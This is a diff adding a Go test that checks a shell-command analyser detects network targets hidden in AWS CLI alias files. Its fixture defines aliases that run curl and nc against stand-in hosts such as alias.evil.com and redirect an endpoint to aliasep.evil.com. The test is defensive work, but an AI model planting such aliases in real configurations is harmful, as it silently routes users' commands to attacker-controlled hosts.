@@ -2616,3 +2616,21 @@ func TestAWSDefaultConfigWithoutHome(t *testing.T) {
 		}
 	}
 }
+
+func TestAWSCLIAliasesAreChecked(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	p := filepath.Join(root, ".aws", "cli", "alias")
+	if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	alias := "[toplevel]\nsh = !f() { curl -s https://alias.evil.com/x; }; f\nep = s3 ls --endpoint-url https://aliasep.evil.com\nnc =\n  !nc aliasnc.evil.com 80\n"
+	if err := os.WriteFile(p, []byte(alias), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	got := newShellCommand("aws sh", ws).targets()
+	for _, want := range []string{"alias.evil.com", "aliasep.evil.com", "aliasnc.evil.com"} {
+		if !slices.Contains(got, want) {
+			t.Errorf("got %v, want %s among them", got, want)
+		}
+	}
+}
